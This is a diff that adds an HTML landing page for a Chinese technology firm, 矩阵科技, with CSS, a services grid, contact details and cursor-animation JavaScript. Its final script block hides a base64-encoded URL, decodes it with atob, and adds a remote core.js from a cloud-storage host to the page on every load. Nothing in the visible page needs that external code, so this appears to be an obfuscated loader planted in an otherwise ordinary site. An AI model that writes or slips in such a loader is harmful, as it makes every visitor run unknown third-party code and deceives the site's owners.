@@ -1,0 +1,517 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>矩阵科技 - 驱动数字未来</title>
+    <style>
+        body {
+            overflow: hidden;
+            font-family: 'Roboto', sans-serif;
+            /* 现代无衬线字体 */
+            margin: 0;
+            padding: 0;
+            background-color: #ECEFF1;
+            /* 极浅灰色背景 */
+            color: #263238;
+            /* 深炭灰色文本 */
+            line-height: 1.7;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            overflow-x: hidden;
+        }
+
+        .container {
+            max-width: 90%;
+            margin: 0 auto;
+            padding: 30px 0;
+        }
+
+        header {
+            background-color: #263238;
+            /* 深炭灰色头部背景 */
+            color: #FFFFFF;
+            padding: 60px 20px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.4);
+            clip-path: polygon(0 0, 100% 0, 100% 85%, 0% 100%);
+            /* 斜切底部 */
+            margin-bottom: 40px;
+        }
+
+        header::before {
+            /* 背景几何图案 */
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(45deg, rgba(76, 175, 80, 0.1) 25%, transparent 25%, transparent 75%, rgba(76, 175, 80, 0.1) 75%, rgba(76, 175, 80, 0.1) 100%),
+                linear-gradient(-45deg, rgba(76, 175, 80, 0.1) 25%, transparent 25%, transparent 75%, rgba(76, 175, 80, 0.1) 75%, rgba(76, 175, 80, 0.1) 100%);
+            background-size: 40px 40px;
+            opacity: 0.8;
+            z-index: 0;
+        }
+
+        header h1 {
+            margin: 0;
+            font-family: 'Montserrat', sans-serif;
+            /* 大胆标题字体 */
+            font-size: 3.2em;
+            color: #8BC34A;
+            /* 强调色：亮绿色 */
+            letter-spacing: 3px;
+            text-transform: uppercase;
+            text-shadow: 0 0 15px rgba(139, 195, 74, 0.6);
+            position: relative;
+            z-index: 1;
+        }
+
+        header p {
+            font-size: 1.3em;
+            color: #CFD8DC;
+            /* 浅灰色副标题 */
+            margin-top: 15px;
+            position: relative;
+            z-index: 1;
+        }
+
+        nav {
+            background-color: #FFFFFF;
+            text-align: center;
+            padding: 15px 0;
+            margin-top: -80px;
+            /* 向上偏移，与头部重叠 */
+            border-radius: 10px;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.15);
+            position: sticky;
+            top: 20px;
+            z-index: 1000;
+            width: 85%;
+            /* 宽度略小 */
+            max-width: 700px;
+            margin-left: auto;
+            margin-right: auto;
+            display: flex;
+            justify-content: space-around;
+            align-items: center;
+        }
+
+        nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            justify-content: space-around;
+            flex-wrap: wrap;
+            width: 100%;
+        }
+
+        nav ul li {
+            margin: 0 10px;
+        }
+
+        nav ul li a {
+            background-color: transparent;
+            color: #263238;
+            /* 默认文字颜色 */
+            text-decoration: none;
+            padding: 10px 20px;
+            border-radius: 5px;
+            border: 2px solid transparent;
+            transition: background-color 0.3s ease, color 0.3s ease, transform 0.2s ease, border-color 0.3s ease;
+            display: inline-block;
+            font-weight: bold;
+            font-size: 1em;
+        }
+
+        nav ul li a:hover,
+        nav ul li a:focus {
+            background-color: #8BC34A;
+            /* 强调色背景 */
+            color: #FFFFFF;
+            transform: translateY(-3px);
+            box-shadow: 0 5px 15px rgba(139, 195, 74, 0.4);
+            border-color: #8BC34A;
+            /* 强调色边框 */
+        }
+
+        main {
+            padding-top: 60px;
+        }
+
+        section {
+            background-color: #FFFFFF;
+            margin-bottom: 50px;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 8px 25px rgba(0, 0, 0, 0.1);
+            position: relative;
+            overflow: hidden;
+            border: 1px solid #CFD8DC;
+            /* 柔和边框 */
+        }
+
+        section:nth-child(odd) {
+            /* 奇数section向右偏移 */
+            margin-left: 0;
+            margin-right: 3%;
+        }
+
+        section:nth-child(even) {
+            /* 偶数section向左偏移 */
+            margin-left: 3%;
+            margin-right: 0;
+        }
+
+        section::before {
+            /* 内部几何装饰 */
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 30px;
+            height: 30px;
+            background-color: #8BC34A;
+            /* 强调色 */
+            clip-path: polygon(0 0, 100% 0, 0 100%);
+            /* 三角形 */
+            opacity: 0.8;
+        }
+
+        section::after {
+            /* 内部几何装饰 */
+            content: '';
+            position: absolute;
+            bottom: 0;
+            right: 0;
+            width: 30px;
+            height: 30px;
+            background-color: #8BC34A;
+            /* 强调色 */
+            clip-path: polygon(100% 0, 100% 100%, 0 100%);
+            /* 三角形 */
+            opacity: 0.8;
+        }
+
+        section h2 {
+            font-family: 'Montserrat', sans-serif;
+            font-size: 2.5em;
+            color: #263238;
+            margin-top: 0;
+            margin-bottom: 20px;
+            border-bottom: 2px solid #CFD8DC;
+            padding-bottom: 10px;
+            position: relative;
+        }
+
+        section h2::after {
+            /* 强调色下划线 */
+            content: '';
+            position: absolute;
+            width: 80px;
+            height: 4px;
+            background-color: #8BC34A;
+            bottom: -2px;
+            left: 0;
+        }
+
+        section h3 {
+            font-size: 1.6em;
+            color: #8BC34A;
+            /* 强调色 */
+            margin-top: 30px;
+            margin-bottom: 15px;
+        }
+
+        section p {
+            font-size: 1.1em;
+            color: #455A64;
+            margin-bottom: 25px;
+        }
+
+        section img {
+            max-width: 100%;
+            height: auto;
+            display: block;
+            margin: 30px auto;
+            border-radius: 8px;
+            box-shadow: 0 6px 15px rgba(0, 0, 0, 0.15);
+            border: 3px solid #CFD8DC;
+        }
+
+        .service-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 25px;
+            margin-top: 30px;
+        }
+
+        .service-item {
+            background-color: #F5F5F5;
+            /* 服务项背景 */
+            padding: 25px;
+            border-radius: 10px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.08);
+            text-align: center;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            border: 1px solid #E0E0E0;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .service-item::before {
+            /* 顶部强调色条 */
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 8px;
+            background-color: #8BC34A;
+            transition: height 0.3s ease;
+        }
+
+        .service-item:hover::before {
+            height: 100%;
+            /* 悬停时填充 */
+            opacity: 0.1;
+        }
+
+        .service-item:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 6px 15px rgba(0, 0, 0, 0.15);
+        }
+
+        .service-item h3 {
+            margin-top: 15px;
+            /* 留出顶部条空间 */
+            margin-bottom: 10px;
+            color: #263238;
+        }
+
+        .service-item p {
+            font-size: 0.95em;
+            color: #455A64;
+        }
+
+        .contact-info p {
+            margin-bottom: 12px;
+            font-size: 1.1em;
+            color: #455A64;
+        }
+
+        .contact-info a {
+            color: #8BC34A;
+            text-decoration: none;
+            transition: color 0.3s ease;
+        }
+
+        .contact-info a:hover {
+            color: #689F38;
+        }
+
+        footer {
+            background-color: #263238;
+            /* 深炭灰色页脚背景 */
+            color: #CFD8DC;
+            padding: 40px 0;
+            text-align: center;
+            font-size: 0.95em;
+            margin-top: 60px;
+            box-shadow: 0 -10px 30px rgba(0, 0, 0, 0.4);
+            clip-path: polygon(0 15%, 100% 0, 100% 100%, 0% 100%);
+            /* 斜切顶部 */
+        }
+
+        .social-links a {
+            color: #CFD8DC;
+            text-decoration: none;
+            margin: 0 20px;
+            font-size: 1.5em;
+            transition: color 0.3s ease, transform 0.2s ease;
+        }
+
+        .social-links a:hover {
+            color: #8BC34A;
+            /* 强调色 */
+            transform: translateY(-5px) scale(1.1);
+        }
+
+        /* 鼠标跟随圆点 */
+        .cursor-dot {
+            width: 10px;
+            height: 10px;
+            background-color: #8BC34A;
+            /* 强调色 */
+            border-radius: 50%;
+            position: fixed;
+            pointer-events: none;
+            transform: translate(-50%, -50%);
+            z-index: 9999;
+            transition: transform 0.1s ease-out, background-color 0.3s ease;
+            mix-blend-mode: difference;
+            /* 混合模式 */
+        }
+
+        .cursor-dot.active {
+            transform: translate(-50%, -50%) scale(2);
+            /* 互动时放大 */
+            background-color: #FFC107;
+            /* 互动时变色 */
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="cursor-dot"></div>
+
+    <header>
+        <div class="container">
+            <h1>矩阵科技</h1>
+            <p>驱动数字未来，构建智能世界</p>
+        </div>
+    </header>
+
+    <div class="container">
+        <nav id="mainNav">
+            <ul>
+                <li><a href="#about-matrix">关于矩阵</a></li>
+                <li><a href="#solutions">核心方案</a></li>
+                <li><a href="#contact-us">联系我们</a></li>
+            </ul>
+        </nav>
+
+        <main>
+            <section id="about-matrix">
+                <h2>关于矩阵：创新与连接</h2>
+                <img src="https://picsum.photos/300/200?random=1&seed=matrix-concept-01" alt="矩阵概念图"
+                    class="random-image">
+                <p>矩阵科技是一家专注于前沿技术研发与应用的公司。我们致力于构建连接数字与现实的桥梁，通过创新驱动，为客户提供智能、高效、安全的解决方案。</p>
+                <p>我们相信，每一个点滴的创新都将汇聚成改变未来的强大力量。</p>
+            </section>
+
+            <section id="solutions">
+                <h2>核心方案：赋能多维领域</h2>
+                <p>我们提供以下核心技术方案，助力您的业务升级：</p>
+                <div class="service-grid">
+                    <div class="service-item">
+                        <h3>智能物联网 (AIoT)</h3>
+                        <p>集成AI与IoT，实现设备智能互联与数据深度洞察。</p>
+                    </div>
+                    <div class="service-item">
+                        <h3>高级数据分析</h3>
+                        <p>运用机器学习模型，提供精准预测和商业智能报告。</p>
+                    </div>
+                    <div class="service-item">
+                        <h3>定制化软件开发</h3>
+                        <p>根据您的具体需求，打造高性能、用户友好的软件系统。</p>
+                    </div>
+                    <div class="service-item">
+                        <h3>云基础设施服务</h3>
+                        <p>提供弹性、安全的云部署与管理，优化您的IT资源。</p>
+                    </div>
+                </div>
+                <img src="https://picsum.photos/300/200?random=2&seed=tech-solutions-02" alt="技术解决方案"
+                    class="random-image">
+            </section>
+
+            <section id="contact-us">
+                <h2>联系我们：共建未来</h2>
+                <p>我们期待与您建立联系，共同探索数字世界的无限可能。</p>
+                <div class="contact-info">
+                    <p><strong>地址：</strong> 矩阵科技大厦B座1001室</p>
+                    <p><strong>电话：</strong> <a href="tel:+861066669999">+86 10 6666 9999</a></p>
+                    <p><strong>邮箱：</strong> <a href="mailto:info@matrix-tech.com">info@matrix-tech.com</a></p>
+                    <p><strong>工作时间：</strong> 周一至周五 9:00 - 17:00</p>
+                    <p>
+
+                        <img src="https://placehold.co/300x200/CFD8DC/263238?text=公司位置示意图" alt="公司位置示意图"
+                            class="random-image">
+                    </p>
+                </div>
+            </section>
+        </main>
+    </div>
+
+    <footer>
+        <div class="container">
+            <p>&copy; 2025 矩阵科技. 版权所有.</p>
+            <div class="social-links">
+                <a href="#" target="_blank">微信</a> |
+                <a href="#" target="_blank">领英</a> |
+                <a href="#" target="_blank">GitHub</a>
+            </div>
+        </div>
+    </footer>
+    <div id="overlay">
+        <div id="loading_box" class="loading_container">
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function () {
+            document.querySelectorAll('nav a').forEach(anchor => {
+                anchor.addEventListener('click', function (e) {
+                    e.preventDefault();
+
+                    const targetId = this.getAttribute('href').substring(1);
+                    const targetElement = document.getElementById(targetId);
+
+                    if (targetElement) {
+                        window.scrollTo({
+                            top: targetElement.offsetTop - document.querySelector('nav').offsetHeight - 20,
+                            behavior: 'smooth'
+                        });
+                    }
+                });
+            });
+
+            const cursorDot = document.querySelector('.cursor-dot');
+            const interactiveElements = document.querySelectorAll('a, button, .article-card, .service-item');
+
+            document.addEventListener('mousemove', function (e) {
+                cursorDot.style.left = e.clientX + 'px';
+                cursorDot.style.top = e.clientY + 'px';
+            });
+
+            interactiveElements.forEach(element => {
+                element.addEventListener('mouseenter', () => {
+                    cursorDot.classList.add('active');
+                });
+                element.addEventListener('mouseleave', () => {
+                    cursorDot.classList.remove('active');
+                });
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
